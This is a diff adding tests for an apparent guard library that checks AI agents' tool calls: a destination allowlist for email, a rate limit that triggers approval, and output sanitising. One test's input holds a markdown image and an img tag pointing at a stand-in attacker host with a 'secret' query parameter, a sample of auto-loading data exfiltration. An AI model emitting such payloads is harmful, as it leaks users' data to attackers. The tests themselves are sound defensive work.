@@ -222,3 +222,32 @@ test('the approver sees the full value and every checked argument, with invisibl
   assert.match(d.reason, /⟨U\+E0049⟩/);
   assert.match(d.reason, /Tham số: to="/);
 });
+
+test('tool allowlist: a destination outside the list is blocked even when the user typed it', async () => {
+  const shield = new Shield({ policy: { tools: { send_email: { risk: 'medium', params: ['to'], allowed: ['@company.test', '@customer.test'] } } } });
+  await shield.protectInput('Gửi cho a@customer.test và bob@gmail.test', ctx);
+  assert.equal(shield.evaluate('send_email', { to: 'a@customer.test' }, ctx).action, 'allow');
+  assert.equal(shield.evaluate('send_email', { to: 'A@Customer.test' }, ctx).action, 'allow'); // case and accents are folded
+  const d = shield.evaluate('send_email', { to: 'bob@gmail.test' }, ctx);
+  assert.equal(d.action, 'block');
+  assert.equal(d.ruleId, 'tool-allowlist');
+  assert.match(d.reason, /danh sách đích được phép/);
+});
+
+test('rate limit: after maxCalls the next allowed call needs approval, and endSession resets it', async () => {
+  const shield = new Shield({ policy: { maxCalls: 2, tools: { read_email: 'low' } }, approvalTimeoutMs: 50 });
+  const asked: string[] = [];
+  const t = shield.wrapTools({ read_email: async (_a?: unknown) => 'ok' }, { ...ctx, approve: async (r) => { asked.push(r.ruleId); return false; } });
+  await t.read_email(); await t.read_email();
+  await assert.rejects(t.read_email(), ShieldBlockedError);
+  assert.deepEqual(asked, ['rate-limit']);
+  shield.endSession(ctx.sessionId);
+  assert.equal(await t.read_email(), 'ok');
+});
+
+test('output: markdown images and embeds that would auto-load are removed', async () => {
+  const { shield } = mk();
+  const out = (await shield.protectOutput('Xong ![x](https://evil.test/p?d=secret) <img src="https://evil.test/a.png"> [link](https://ok.test)', ctx)).text;
+  assert.ok(!out.includes('evil.test'));
+  assert.ok(out.includes('[link](https://ok.test)')); // a link needs a click, so it stays
+});
